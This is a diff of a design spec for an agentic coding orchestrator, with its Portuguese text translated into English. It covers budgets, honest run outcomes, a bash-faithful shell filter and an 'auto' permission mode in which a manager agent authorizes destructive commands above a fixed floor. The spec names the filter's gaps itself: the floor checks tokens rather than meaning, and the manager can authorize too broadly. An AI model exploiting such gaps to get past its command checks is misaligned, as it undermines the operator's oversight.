+- **Origin:** real run `20261005T170638-8b305b` in the observatório (Opus 5.5 as manager, 4 delegations, `outcome = completed`).
+- **Problem:** (1) the children of `delegate`/`spawn_team` took calls, tokens and USD from the normal `[budget]` (`max_llm_calls = 80`) and stopped with `budget_exceeded: maxLlmCalls (gasto=70 teto=70)` and `(gasto=80 teto=80)`; (2) the manager's `commit` failed inside the jail with `exit=128: Author identity unknown`; (3) even so the run ended `completed`, because the outcome was only the manager's `result.ok`.
+- **Proposal (delivered):** (1) in `--agentic`, manager and children use `[budget_agentic]`; the child's slice is the usual one over the agentic ceiling (A40). (2) `commit` resolves the identity on the host (the project's `git config` → `[git] user_name/user_email` → `hx <hx@localhost>`) and passes it as `GIT_AUTHOR_*`/`GIT_COMMITTER_*` in the command (A41). (3) Events `commit_failed` (git failure) and `delegate_done` (end of each `delegate`, with `ok` and `reason`); `child_done` gains `reason`. The `AgenticLedger` reads the run's events and gives `halted_commit_failed` or `halted_delegation_failed` with `failureClass` and `incomplete` in `report.json` and in `agentic_run_end` (A42, A43). (4) The result of a `commit` that did not deliver and the report of a child with `ok=false` tell the manager that the run does not end `completed`; the `manager` profile opens the final message with that.
+- **Files:** `src/orchestrator/machine.ts` (`runAgentic`, `finishAgentic`), `src/orchestrator/agentic-outcome.ts` (new), `src/tools/agentic.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`, `src/config/index.ts` (`[git]`), `.ai/agents/manager.md`
+- **Effort** P · **Risk** an agentic run without any commit stays `completed` (§12.2) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q52.1 | No `--agentic`, os tetos do run para gerente e filhos vêm de `[budget_agentic]`; o filho recebe a fatia do teto agêntico: com `[budget] max_llm_calls` baixo e `[budget_agentic] max_llm_calls = 0` o filho não para por `maxLlmCalls`; a fatia em USD sai do teto agêntico; com teto agêntico ligado o filho para nele | `test/orchestrator/agentic-honesto.test.ts` "AG.1" (três casos) |
-| Q52.2 | O `commit` passa `GIT_AUTHOR_NAME/EMAIL` e `GIT_COMMITTER_NAME/EMAIL` do `git config` do projeto no host, ou do `[git]` do config, ou `hx <hx@localhost>`; `git commit` funciona dentro do ai-jail real | `test/tools/agentic.test.ts` "AG.2" e "D11" (ambiente no comando); `test/operations/jail-git.test.ts` "AG.2" (commit no ai-jail real, pulado sem ele) |
-| Q52.3 | Commit final que falhou (git ou portões) → `halted_commit_failed` (classe `env`/`agent`); delegação com `ok=false` sem nova tentativa ok do mesmo agente → `halted_delegation_failed` (classe `budget` quando parou por orçamento); `report.json` e `agentic_run_end` trazem `outcome`, `failureClass` e `incomplete`; commit que falhou e depois deu certo, delegação refeita com sucesso e tudo ok → `completed` | `test/orchestrator/agentic-honesto.test.ts` "AG.3"; `test/tools/agentic.test.ts` "AG.3" (`commit_failed` só em falha do git) |
-| Q52.4 | O gerente é avisado pelo resultado das ferramentas e o perfil `manager` manda abrir a mensagem final com o commit que falhou ou a delegação pendente | leitura de `.ai/agents/manager.md` (Output) e de `NOT_DELIVERED`/`FAILED_NOTE` em `src/tools/{agentic,subagent}.ts` |
-| Q52.5 | SPEC-0013 ganha Q52 com critérios e evidência, A40–A43 na §4.1 e o HANDOFF atualizado | `bun src/cli.ts wiki lint` sem erro |
-| Q52.6 | `bun run check` verde; CI verde | `gh run list --branch fix/agentico-honesto` |
+| Q52.1 | In `--agentic`, the run's ceilings for manager and children come from `[budget_agentic]`; the child receives the slice of the agentic ceiling: with a low `[budget] max_llm_calls` and `[budget_agentic] max_llm_calls = 0` the child does not stop on `maxLlmCalls`; the USD slice comes from the agentic ceiling; with an agentic ceiling on, the child stops at it | `test/orchestrator/agentic-honesto.test.ts` "AG.1" (three cases) |
+| Q52.2 | `commit` passes `GIT_AUTHOR_NAME/EMAIL` and `GIT_COMMITTER_NAME/EMAIL` from the project's `git config` on the host, or from the config's `[git]`, or `hx <hx@localhost>`; `git commit` works inside the real ai-jail | `test/tools/agentic.test.ts` "AG.2" and "D11" (environment in the command); `test/operations/jail-git.test.ts` "AG.2" (commit in the real ai-jail, skipped without it) |
+| Q52.3 | A final commit that failed (git or gates) → `halted_commit_failed` (class `env`/`agent`); a delegation with `ok=false` without a new ok attempt by the same agent → `halted_delegation_failed` (class `budget` when it stopped due to budget); `report.json` and `agentic_run_end` carry `outcome`, `failureClass` and `incomplete`; a commit that failed and then succeeded, a delegation redone successfully and everything ok → `completed` | `test/orchestrator/agentic-honesto.test.ts` "AG.3"; `test/tools/agentic.test.ts` "AG.3" (`commit_failed` only on a git failure) |
+| Q52.4 | The manager is warned by the tools' result and the `manager` profile says to open the final message with the failed commit or the pending delegation | reading of `.ai/agents/manager.md` (Output) and of `NOT_DELIVERED`/`FAILED_NOTE` in `src/tools/{agentic,subagent}.ts` |
+| Q52.5 | SPEC-0013 gains Q52 with criteria and evidence, A40–A43 in §4.1 and the HANDOFF updated | `bun src/cli.ts wiki lint` without error |
+| Q52.6 | `bun run check` green; CI green | `gh run list --branch fix/agentico-honesto` |
 
-### Onda 12 — filtro de comandos fiel ao bash
+### Wave 12 — command filter faithful to bash
 
-#### Q53 · Barras invertidas no `run_command` como no bash
-- **Origem:** run real `20261005T201818-f5c59e` no observatório (F3d-3): 8 `grep` de leitura recusados com `unclosed double quote` ou `'kind' is not in the allowlist`.
-- **Problema:** `parseCommand` fechava as aspas duplas no primeiro `"`, mesmo escapado (`\"`), e não tratava `\` fora de aspas; o resto da regex saía das aspas e o `|` virava pipe. Cada recusa custa uma iteração ao agente.
-- **Proposta (entregue):** regras de escape do bash dentro e fora de aspas (A44); `$(` e `` ` `` sem escape continuam recusados; barra final recusada.
-- **Arquivos:** `src/tools/shell.ts`, `test/tools/shell-quotes.test.ts`
-- **Esforço** P · **Risco** construções que o filtro não modela (§12.2) · **P1** · **Implementado**
+#### Q53 · Backslashes in `run_command` as in bash
+- **Origin:** real run `20261005T201818-f5c59e` in the observatório (F3d-3): 8 read-only `grep`s refused with `unclosed double quote` or `'kind' is not in the allowlist`.
+- **Problem:** `parseCommand` closed double quotes at the first `"`, even escaped (`\"`), and did not handle `\` outside quotes; the rest of the regex left the quotes and the `|` became a pipe. Each refusal costs the agent an iteration.
+- **Proposal (delivered):** bash escape rules inside and outside quotes (A44); unescaped `$(` and `` ` `` stay refused; a trailing backslash refused.
+- **Files:** `src/tools/shell.ts`, `test/tools/shell-quotes.test.ts`
+- **Effort** P · **Risk** constructs the filter does not model (§12.2) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q53.1 | Os 5 comandos reais recusados viram uma parte só, com o mesmo argv que o bash produz | `test/tools/shell-quotes.test.ts` "Q53.1" (compara com `bash`) |
-| Q53.2 | `\|`, `\;` e `\ ` fora de aspas são literais como no bash | "Q53.2" |
-| Q53.3 | Entre aspas duplas só `\"`, `\\`, `\$` e `` \` `` escapam | "Q53.3" |
-| Q53.4 | Operador real continua dividindo; `$(`/`` ` `` sem escape recusados, escapados são texto; aspas abertas e barra final são erro | "Q53.4" |
-| Q53.5 | `bun run check` verde; CI verde | `gh run list --branch fix/shell-escape-aspas` |
-### Onda 13 — medição por chamada e ruído do proxy
+| Q53.1 | The 5 real refused commands become a single part, with the same argv bash produces | `test/tools/shell-quotes.test.ts` "Q53.1" (compares with `bash`) |
+| Q53.2 | `\|`, `\;` and `\ ` outside quotes are literal as in bash | "Q53.2" |
+| Q53.3 | Inside double quotes only `\"`, `\\`, `\$` and `` \` `` escape | "Q53.3" |
+| Q53.4 | A real operator still splits; unescaped `$(`/`` ` `` refused, escaped ones are text; open quotes and a trailing backslash are an error | "Q53.4" |
+| Q53.5 | `bun run check` green; CI green | `gh run list --branch fix/shell-escape-aspas` |
+### Wave 13 — per-call measurement and proxy noise
 
-#### Q54 · `llm_call` com duração, modelo servido e cache; 400/401 do proxy; delegação que lança
-- **Origem:** journal do CLIProxy local em 2026-10-05 (602×200, 123×400, 39×401, 1×499 em 3 h de tráfego do hx) e runs reais do observatório (`.ai/runs/*/events.jsonl`; `20261005T121450-bbfaa9`, `20261005T195827-4daede`, `20261005T203037-248ba4`).
-- **Problema:** (1) o `llm_call` não trazia duração, nem o modelo pedido quando a cadeia de fallback trocou (`claude-sonnet-5-5` → `claude-sonnet-5`), nem cache por chamada (só o agregado do `run_end`); o `LLMClient.onEvent` nunca foi ligado em produção, então `llm_retry` e `cost_unknown` não chegavam ao `events.jsonl`. (2) O par `400 | 1ms` → `200` no journal é o hx: o boot do proxy às 08:08, 13:54 e 16:02 registrou `startup model refresh: fetch failed from all URLs, keeping current data` e o catálogo ficou sem `claude-sonnet-5-5`; cada chamada recebia `400 unknown provider for model claude-sonnet-5-5` (`code: model_not_found`, `llm_error` do run `20261005T121450-bbfaa9`) e o hx caía no fallback e dava `200`. Os ids e as latências mostram a ordem real: o 400 vem **antes**, e o 200 seguinte é o fallback (ex.: `0000011b 400 1ms` às 09:19:09, `0000011c 200 4.171s` às 09:19:13). Foram 196 400s no dia, todos entre 09h e 16h55. Depois do restart das 16:55, com `startup model refresh completed`, não houve nenhum 400. O hx redescobria a cada chamada que o modelo não existia. (3) Os 401 chegam em trios (`GET /models`, `POST /chat/completions`, `GET /models`) a cada `bun test`: `test/cli.test.ts` sobe `hx run`/`--agentic`/`--headless` com `HX_PROXY_KEY=invalida` sem `base_url` e batia no proxy real; os testes do `doctor`, com a chave real, somavam ~36 `GET /models`. Reproduzido rodando a suíte por diretório e contando o journal. Nenhum caminho de produção manda requisição sem chave. (4) O CLIProxy reescreve nomes de ferramenta em aliases para o OAuth do Claude e às vezes não os desfaz: `HTTP 500 … restore Claude OAuth tool name from streaming response: cannot restore Claude OAuth MCP tool alias "mcp__economy_require__edit_file_placeholder": no unique request-local match` (run `20261005T203037-248ba4`); em outros runs os aliases vazaram como tool calls (`mcp__economy_require` em `20261005T124220-7ded9b` e `…130658-6602e3`, `meadow_read_file`/`acid_list_dir` em `20261005T195827-4daede`) e o modelo recebeu `ERROR: unknown tool`. (5) No run `20261005T203037-248ba4` o filho reviewer (`gpt-5.6-terra`) lançou `LLMError: HTTP 429 … usage_limit_reached`, o `delegate` virou `ERROR: running 'delegate' failed` sem `delegate_done` e o run terminou `completed`; o 429 não caiu em fallback porque o `config.toml` do projeto não tinha cadeia para o terra (a cadeia `terra → sonnet-5` só existia no `config.toml` do repo do hx, embora o perfil `reviewer` vanilla chegue a todo projeto).
-- **Proposta (entregue):** (1) `llm_call` ganha `requestedModel`, `durationMs`, `cachedTokens` e `cacheCreationTokens`; `model` continua sendo o modelo servido; novo evento `model_fallback` `{from, to, status, detail}`; o Orchestrator liga o `onEvent` do cliente ao `EventLog`; o Langfuse leva os campos novos no `metadata` da generation (A45). (2) O `LLMClient` lembra por 15 min o modelo que deu `model_not_found` e vai direto ao fallback (A46). (3) `test/cli.test.ts` usa um proxy falso que responde 401 (A46). (4) O 500 de alias não restaurado repete como 502/503/504, e nome de ferramenta com cara de alias recebe a dica do nome real (A47). (5) Filho que lança conta como delegação que falhou (A48), e as cadeias padrão dos modelos dos perfis vanilla ficam sob as do projeto, com aviso no `hx doctor` (A49).
-- **Arquivos:** `src/kernel/llm.ts`, `src/kernel/loop.ts` (só o payload do `llm_call`), `src/observability/langfuse.ts`, `src/orchestrator/machine.ts` (`onEvent`), `src/tools/registry.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`, `src/config/index.ts`, `src/cli.ts` (doctor), `test/cli.test.ts`
-- **Esforço** P · **Risco** a falha de refresh do catálogo é do proxy e segue acontecendo no boot sem rede (o hx só para de repetir o 400) · **P1** · **Implementado**
+#### Q54 · `llm_call` with duration, served model and cache; 400/401 from the proxy; delegation that throws
+- **Origin:** the local CLIProxy journal on 2026-10-05 (602×200, 123×400, 39×401, 1×499 in 3 h of hx traffic) and real observatório runs (`.ai/runs/*/events.jsonl`; `20261005T121450-bbfaa9`, `20261005T195827-4daede`, `20261005T203037-248ba4`).
+- **Problem:** (1) `llm_call` carried neither the duration, nor the requested model when the fallback chain switched (`claude-sonnet-5-5` → `claude-sonnet-5`), nor the per-call cache (only the `run_end` aggregate); `LLMClient.onEvent` was never wired in production, so `llm_retry` and `cost_unknown` did not reach `events.jsonl`. (2) The `400 | 1ms` → `200` pair in the journal is hx: the proxy's boot at 08:08, 13:54 and 16:02 logged `startup model refresh: fetch failed from all URLs, keeping current data` and the catalog was left without `claude-sonnet-5-5`; each call received `400 unknown provider for model claude-sonnet-5-5` (`code: model_not_found`, `llm_error` of run `20261005T121450-bbfaa9`) and hx fell to the fallback and got `200`. The ids and latencies show the real order: the 400 comes **before**, and the following 200 is the fallback (e.g. `0000011b 400 1ms` at 09:19:09, `0000011c 200 4.171s` at 09:19:13). There were 196 400s that day, all between 09h and 16h55. After the 16:55 restart, with `startup model refresh completed`, there was no 400 at all. hx rediscovered on every call that the model did not exist. (3) The 401s arrive in trios (`GET /models`, `POST /chat/completions`, `GET /models`) on every `bun test`: `test/cli.test.ts` starts `hx run`/`--agentic`/`--headless` with `HX_PROXY_KEY=invalida` without `base_url` and hit the real proxy; the `doctor` tests, with the real key, added ~36 `GET /models`. Reproduced by running the suite per directory and counting the journal. No production path sends a request without a key. (4) CLIProxy rewrites tool names into aliases for Claude's OAuth and sometimes does not undo them: `HTTP 500 … restore Claude OAuth tool name from streaming response: cannot restore Claude OAuth MCP tool alias "mcp__economy_require__edit_file_placeholder": no unique request-local match` (run `20261005T203037-248ba4`); in other runs the aliases leaked as tool calls (`mcp__economy_require` in `20261005T124220-7ded9b` and `…130658-6602e3`, `meadow_read_file`/`acid_list_dir` in `20261005T195827-4daede`) and the model received `ERROR: unknown tool`. (5) In run `20261005T203037-248ba4` the reviewer child (`gpt-5.6-terra`) threw `LLMError: HTTP 429 … usage_limit_reached`, the `delegate` became `ERROR: running 'delegate' failed` without `delegate_done` and the run ended `completed`; the 429 did not fall to a fallback because the project's `config.toml` had no chain for terra (the `terra → sonnet-5` chain only existed in the hx repo's `config.toml`, even though the vanilla `reviewer` profile reaches every project).
+- **Proposal (delivered):** (1) `llm_call` gains `requestedModel`, `durationMs`, `cachedTokens` and `cacheCreationTokens`; `model` stays the served model; new event `model_fallback` `{from, to, status, detail}`; the Orchestrator wires the client's `onEvent` to the `EventLog`; Langfuse carries the new fields in the generation's `metadata` (A45). (2) The `LLMClient` remembers for 15 min the model that gave `model_not_found` and goes straight to the fallback (A46). (3) `test/cli.test.ts` uses a fake proxy that answers 401 (A46). (4) The unrestored-alias 500 retries like 502/503/504, and an alias-looking tool name gets the hint with the real name (A47). (5) A child that throws counts as a failed delegation (A48), and the default chains of the vanilla profiles' models sit under the project's, with a warning in `hx doctor` (A49).
+- **Files:** `src/kernel/llm.ts`, `src/kernel/loop.ts` (only the `llm_call` payload), `src/observability/langfuse.ts`, `src/orchestrator/machine.ts` (`onEvent`), `src/tools/registry.ts`, `src/tools/subagent.ts`, `src/tools/team.ts`, `src/config/index.ts`, `src/cli.ts` (doctor), `test/cli.test.ts`
+- **Effort** P · **Risk** the catalog refresh failure belongs to the proxy and keeps happening on a boot without network (hx only stops repeating the 400) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q54.1 | `llm_call` traz `durationMs` (do envio ao fim da resposta, streaming incluso), `requestedModel` e `model` servido (diferentes só com fallback), `cachedTokens`/`cacheCreationTokens` quando o provedor os reporta; `model_fallback {from,to,status,detail}` a cada troca; `llm_retry`/`model_fallback`/`cost_unknown` chegam ao EventLog | `test/kernel/llm-medicao.test.ts` "Q54.1" (fallback, sem fallback, streaming); `test/kernel/loop.test.ts` "Q54.1"; `test/orchestrator/e2e-fake-llm.test.ts` "Q54.1" |
-| Q54.2 | Modelo que deu `model_not_found` não é repedido por 15 min (vai direto ao fallback); depois disso, volta a ser tentado | `test/kernel/llm-medicao.test.ts` "Q54.2" |
-| Q54.3 | Campos existentes do `llm_call` com nome e semântica de antes (`model`, `inTokens`, `outTokens`, `usd`); Langfuse com `usageDetails` igual e os campos novos no `metadata` | `test/observability/langfuse.test.ts` "Q54.3" e os testes anteriores do exportador |
-| Q54.4 | 500 `restore Claude OAuth tool …` repete no mesmo modelo (com `llm_retry`); outro 500 continua sem repetir; nome desconhecido `<prefixo>_<ferramenta>` ou `mcp__…` recebe a dica, sem executar (2026-10-12: alias com candidato único é executado (decisão do operador), com gates no nome real; ver A47) | `test/kernel/llm-medicao.test.ts` "Q54.4"; `test/tools/registry.test.ts` "Q54.4"; `test/kernel/loop.test.ts` "Q54.4" |
-| Q54.5 | A suíte não toca o proxy real: os testes do CLI apontam `base_url` para um proxy falso e com isso deixam de gerar os trios de 401 no journal | `test/cli.test.ts` "Q54.5" (vermelho sem o `base_url`: 0 hits no falso) |
-| Q54.6 | Filho de `delegate` que lança emite `delegate_done ok=false reason=llm_error\|exception` e o erro segue para a ferramenta; em `spawn_team` vira resultado com falha e `child_done ok=false`, e o irmão segue; o run termina `halted_delegation_failed`, a menos que uma nova delegação ok ao mesmo agente aconteça depois | `test/orchestrator/agentic-honesto.test.ts` "Q54.6"; `test/tools/team.test.ts` "Q54.6" |
-| Q54.7 | Cadeias padrão dos modelos dos perfis vanilla (`claude-sonnet-5-5`, `claude-opus-5-5`, `gpt-5.6-terra`, `claude-haiku-4-5-20251001`, `gpt-oss-120b-medium`) ficam sob as do usuário/projeto, que vencem modelo a modelo (`[]` desliga); `hx doctor` lista modelo de papel ou perfil sem cadeia (texto e `fallback.semCadeia` no `--json`) | `test/config.test.ts` "Q54.7"; `test/cli.test.ts` "Q54.7" |
-| Q54.8 | SPEC-0013 ganha Q54 com evidência, A45–A49 na §4.1 e o HANDOFF atualizado | `bun src/cli.ts wiki lint` sem erro |
-| Q54.9 | `bun run check` verde; CI verde | `gh run list --branch fix/llm-call-campos-e-400` |
-### Onda 14 — modo de permissão `auto`
+| Q54.1 | `llm_call` carries `durationMs` (from sending to the end of the response, streaming included), `requestedModel` and the served `model` (different only with fallback), `cachedTokens`/`cacheCreationTokens` when the provider reports them; `model_fallback {from,to,status,detail}` on each switch; `llm_retry`/`model_fallback`/`cost_unknown` reach the EventLog | `test/kernel/llm-medicao.test.ts` "Q54.1" (fallback, no fallback, streaming); `test/kernel/loop.test.ts` "Q54.1"; `test/orchestrator/e2e-fake-llm.test.ts` "Q54.1" |
+| Q54.2 | A model that gave `model_not_found` is not requested again for 15 min (goes straight to the fallback); after that, it is tried again | `test/kernel/llm-medicao.test.ts` "Q54.2" |
+| Q54.3 | Existing `llm_call` fields with the same name and semantics as before (`model`, `inTokens`, `outTokens`, `usd`); Langfuse with the same `usageDetails` and the new fields in `metadata` | `test/observability/langfuse.test.ts` "Q54.3" and the exporter's previous tests |
+| Q54.4 | 500 `restore Claude OAuth tool …` retries on the same model (with `llm_retry`); another 500 still does not retry; an unknown name `<prefixo>_<ferramenta>` or `mcp__…` gets the hint, without executing (2026-10-12: an alias with a single candidate is executed (operator's decision), with gates on the real name; see A47) | `test/kernel/llm-medicao.test.ts` "Q54.4"; `test/tools/registry.test.ts` "Q54.4"; `test/kernel/loop.test.ts` "Q54.4" |
+| Q54.5 | The suite does not touch the real proxy: the CLI tests point `base_url` at a fake proxy and thereby stop generating the 401 trios in the journal | `test/cli.test.ts` "Q54.5" (red without the `base_url`: 0 hits on the fake) |
+| Q54.6 | A `delegate` child that throws emits `delegate_done ok=false reason=llm_error\|exception` and the error goes on to the tool; in `spawn_team` it becomes a failed result and `child_done ok=false`, and the sibling carries on; the run ends `halted_delegation_failed`, unless a new ok delegation to the same agent happens afterwards | `test/orchestrator/agentic-honesto.test.ts` "Q54.6"; `test/tools/team.test.ts` "Q54.6" |
+| Q54.7 | Default chains for the vanilla profiles' models (`claude-sonnet-5-5`, `claude-opus-5-5`, `gpt-5.6-terra`, `claude-haiku-4-5-20251001`, `gpt-oss-120b-medium`) sit under the user's/project's, which win model by model (`[]` turns one off); `hx doctor` lists a role or profile model without a chain (text and `fallback.semCadeia` in the `--json`) | `test/config.test.ts` "Q54.7"; `test/cli.test.ts` "Q54.7" |
+| Q54.8 | SPEC-0013 gains Q54 with evidence, A45–A49 in §4.1 and the HANDOFF updated | `bun src/cli.ts wiki lint` without error |
+| Q54.9 | `bun run check` green; CI green | `gh run list --branch fix/llm-call-campos-e-400` |
+### Wave 14 — `auto` permission mode
 
-#### Q55 · Modo auto: agentes decidem dentro do jail e de um piso determinístico
-- **Origem:** pedido do operador (2026-10-05): "Ajuste para os projetos poderem rodar com automode, tem como fazer isso, fazendo com que comandos destrutivos precisem de permissão." Revisão do operador no mesmo dia: "Eu não quero ter que aprovar permissões, apenas um automode está bom para mim, os agentes mais inteligentes deveriam ter a liberdade de rodar os comandos necessários ou autorizar os comandos necessários para completar tarefas." (Q53 e Q54 estão em outras branches; ordem de merge Q53 → Q54 → Q55.)
-- **Problema:** só havia `strict` (allowlist + hooks negam) e `--unsafe-yolo`. Fora da allowlist o agente recebia `BLOCKED: … Ask the human to authorize it.`, sem canal para isso.
-- **Proposta (entregue, [ADR-0024](../adr/ADR-0024-modo-de-permissao-auto-agentes-decidem-dentro-do-jail-e-de-um-piso-deterministico.md)):** (1) `[permissions] mode = "strict" | "auto"` (padrão `strict`), `hx run|resume --permission-mode`, no `hx doctor`. (2) No `auto`: piso que ninguém autoriza; destrutivo só para perfil com `authority: true` (o `manager`) ou com autorização dele; allowlisted e o resto rodam direto (A50, A54). (3) `authorize(agent, pattern, reason)` do gerente; o filho bloqueado relata e a próxima delegação passa (A52, A53). (4) Sem gerente (workflow, workers): destrutivo BLOCKED com explicação (A55). (5) Eventos `auto_command`/`auto_blocked`/`authorization_granted`, `authorizations.jsonl` e `hx authorizations [--run] [--json]` (A56). (6) Fora do jail, aviso `auto_without_jail` (A51). (7) Texto para o modelo por papel (A56).
-- **Arquivos:** `src/permissions/{policy,auto,commands,paths,mode}.ts` (novos), `src/cli-commands/authorizations.ts` (novo), `src/hooks/registry.ts`, `src/kernel/loop.ts`, `src/tools/{shell,registry}.ts`, `src/subagents/profiles.ts`, `src/orchestrator/machine.ts`, `src/prompts/run-context.ts`, `src/config/index.ts`, `src/cli.ts`, `.ai/hooks/{security_monitor,protected_paths}.ts`, `.ai/agents/manager.md`
-- **Esforço** M · **Risco** o piso olha tokens, não semântica (script do projeto chamado por comando benigno); fora do jail a barreira é só o piso; o gerente pode autorizar largo demais (§12.2) · **P1** · **Implementado**
+#### Q55 · Auto mode: agents decide within the jail and a deterministic floor
+- **Origin:** operator's request (2026-10-05): "Adjust it so projects can run with automode — is there a way to do that, making destructive commands require permission." The operator's revision the same day: "I don't want to have to approve permissions, just an automode is fine for me; the smartest agents should have the freedom to run the necessary commands or authorize the necessary commands to complete tasks." (Q53 and Q54 are on other branches; merge order Q53 → Q54 → Q55.)
+- **Problem:** there was only `strict` (allowlist + hooks deny) and `--unsafe-yolo`. Outside the allowlist the agent received `BLOCKED: … Ask the human to authorize it.`, with no channel for that.
+- **Proposal (delivered, [ADR-0024](../adr/ADR-0024-modo-de-permissao-auto-agentes-decidem-dentro-do-jail-e-de-um-piso-deterministico.md)):** (1) `[permissions] mode = "strict" | "auto"` (default `strict`), `hx run|resume --permission-mode`, in `hx doctor`. (2) In `auto`: a floor no one authorizes; destructive actions only for a profile with `authority: true` (the `manager`) or with its authorization; allowlisted and everything else runs directly (A50, A54). (3) The manager's `authorize(agent, pattern, reason)`; the blocked child reports and the next delegation passes (A52, A53). (4) Without a manager (workflow, workers): destructive BLOCKED with an explanation (A55). (5) Events `auto_command`/`auto_blocked`/`authorization_granted`, `authorizations.jsonl` and `hx authorizations [--run] [--json]` (A56). (6) Outside the jail, warning `auto_without_jail` (A51). (7) Text for the model per role (A56).
+- **Files:** `src/permissions/{policy,auto,commands,paths,mode}.ts` (new), `src/cli-commands/authorizations.ts` (new), `src/hooks/registry.ts`, `src/kernel/loop.ts`, `src/tools/{shell,registry}.ts`, `src/subagents/profiles.ts`, `src/orchestrator/machine.ts`, `src/prompts/run-context.ts`, `src/config/index.ts`, `src/cli.ts`, `.ai/hooks/{security_monitor,protected_paths}.ts`, `.ai/agents/manager.md`
+- **Effort** M · **Risk** the floor looks at tokens, not semantics (a project script called by a benign command); outside the jail the barrier is only the floor; the manager may authorize too broadly (§12.2) · **P1** · **Implemented**
 
-| # | Critério | Como se verifica |
+| # | Criterion | How to verify |
 |---|---|---|
-| Q55.1 | `[permissions].mode` lido pelo loader (inválido falha) e mostrado no `hx doctor` (texto e `permissoes` no `--json`); `--permission-mode` sobrepõe e inválido sai 2; padrão `strict` mantém a suíte do shell verde, sem evento `auto_*`, e o BLOCKED diz como o operador libera | `test/cli/permissions.test.ts` "Q55.1"; `test/orchestrator/permissions-auto.test.ts` "Q55.1"; `test/tools/shell.test.ts`; `test/hooks/security-monitor.test.ts` |
-| Q55.2 | Classificador por tabela: cada item do piso nega para todos (mesmo autoridade e autorizado), também em `write_file`/`read_file`; leitura fora da raiz com comando só-leitura passa; cada família destrutiva nega sem autoridade e passa com ela; autorização por tokens exatos/`*`/`path:<glob>`, por agente, cobrindo cada parte; `ask` de hook conta como destrutivo; allowlisted e benigno rodam | `test/permissions/policy.test.ts` |
-| Q55.3 | Workflow em `auto`: benigno fora da allowlist roda com `auto_command`; destrutivo de agente sem autoridade e sem gerente é BLOCKED (`auto_blocked`, nada executa); fora do jail o report traz `auto_without_jail` | `test/orchestrator/permissions-auto.test.ts` "Q55.3" |
-| Q55.4 | Perfil com autoridade roda o destrutivo (`authorizedBy: authority`); o piso o bloqueia mesmo assim | `test/orchestrator/permissions-auto.test.ts` "Q55.4" |
-| Q55.5 | `--agentic`: filho bloqueado com `needs authorization from the manager`; `authorize` do gerente (recusa piso) e nova delegação → roda com `authorizedBy: manager:g1`; `authorization_granted` e `authorizations.jsonl`; workers usam a política sem gerente; `authorize` só para autoridade e só no `auto` | `test/orchestrator/permissions-auto.test.ts` "Q55.5" |
-| Q55.6 | `hx authorizations [--run] [--json]` lista as autorizações, da mais nova, só leitura | `test/cli/permissions.test.ts` "Q55.6" |
-| Q55.7 | O `<run_context>` do `auto` muda por papel (autoridade, filho com gerente, sem gerente), em inglês; o strict não muda o texto | `test/prompts/run-context.test.ts` "Q55" |
-| Q55.8 | ADR-0024, Q55 com A50–A56 na §4.1 e o HANDOFF atualizado | `bun src/cli.ts wiki lint` sem erro |
-| Q55.9 | `bun run check` verde; CI verde | `gh run list --branch feat/modo-auto-aprovacao` |
+| Q55.1 | `[permissions].mode` read by the loader (invalid fails) and shown in `hx doctor` (text and `permissoes` in the `--json`); `--permission-mode` overrides and an invalid one exits 2; the `strict` default keeps the shell suite green, without an `auto_*` event, and the BLOCKED says how the operator allows it | `test/cli/permissions.test.ts` "Q55.1"; `test/orchestrator/permissions-auto.test.ts` "Q55.1"; `test/tools/shell.test.ts`; `test/hooks/security-monitor.test.ts` |
+| Q55.2 | Table-driven classifier: each floor item denies for everyone (even authority and authorized), also in `write_file`/`read_file`; a read outside the root with a read-only command passes; each destructive family denies without authority and passes with it; authorization by exact tokens/`*`/`path:<glob>`, per agent, covering each part; a hook's `ask` counts as destructive; allowlisted and benign run | `test/permissions/policy.test.ts` |
+| Q55.3 | Workflow in `auto`: benign outside the allowlist runs with `auto_command`; destructive from an agent without authority and without a manager is BLOCKED (`auto_blocked`, nothing executes); outside the jail the report carries `auto_without_jail` | `test/orchestrator/permissions-auto.test.ts` "Q55.3" |
+| Q55.4 | A profile with authority runs destructive actions (`authorizedBy: authority`); the floor blocks it anyway | `test/orchestrator/permissions-auto.test.ts` "Q55.4" |
+| Q55.5 | `--agentic`: child blocked with `needs authorization from the manager`; the manager's `authorize` (refuses the floor) and a new delegation → runs with `authorizedBy: manager:g1`; `authorization_granted` and `authorizations.jsonl`; workers use the policy without a manager; `authorize` only for authority and only in `auto` | `test/orchestrator/permissions-auto.test.ts` "Q55.5" |
+| Q55.6 | `hx authorizations [--run] [--json]` lists the authorizations, newest first, read-only | `test/cli/permissions.test.ts` "Q55.6" |
+| Q55.7 | The `auto` `<run_context>` changes per role (authority, child with a manager, without a manager), in English; strict does not change the text | `test/prompts/run-context.test.ts` "Q55" |
+| Q55.8 | ADR-0024, Q55 with A50–A56 in §4.1 and the HANDOFF updated | `bun src/cli.ts wiki lint` without error |
+| Q55.9 | `bun run check` green; CI green | `gh run list --branch feat/modo-auto-aprovacao` |
 
-### Onda 15 — MCP como plano de controle assíncrono
+### Wave 15 — MCP as an asynchronous control plane
 
-#### Q56 · Controle assíncrono do hx pelo MCP
-- **Origem:** decisão do operador (2026-10-05) depois do uso real: `hx__implement` segurava a sessão por 10–40 min e o run morria quando a sessão reiniciava (3 vezes no dia); o registro do projeto (`ai-jail -- hx mcp`) caía com `CONNECTION_CLOSED`.
-- **Proposta (entregue):** servidor fora do jail (A57) com `hx_start`/`hx_status`/`hx_wait`/`hx_report`/`hx_runs`/`hx_interrupt`; o run é `hx run --run-id <id>` destacado (A58, A59); [ADR-0025](../adr/ADR-0025-mcp-do-hx-como-plano-de-controle-assincrono-fora-do-jail.md).
-- **Arquivos:** `src/mcp/control.ts`, `src/mcp/control-tools.ts`, `src/mcp/server.ts`, `src/orchestrator/machine.ts` (`opts.runId`), `src/cli.ts` (`--run-id`, `doctor`), `.mcp.json`
-- **Esforço** M · **Risco** §12.2 · **P1** · **Implementado**
+#### Q56 · Asynchronous control of hx through MCP
+- **Origin:** operator's decision (2026-10-05) after real use: `hx__implement` held the session for 10–40 min and the run died when the session restarted (3 times that day); the project's registration (`ai-jail -- hx mcp`) dropped with `CONNECTION_CLOSED`.
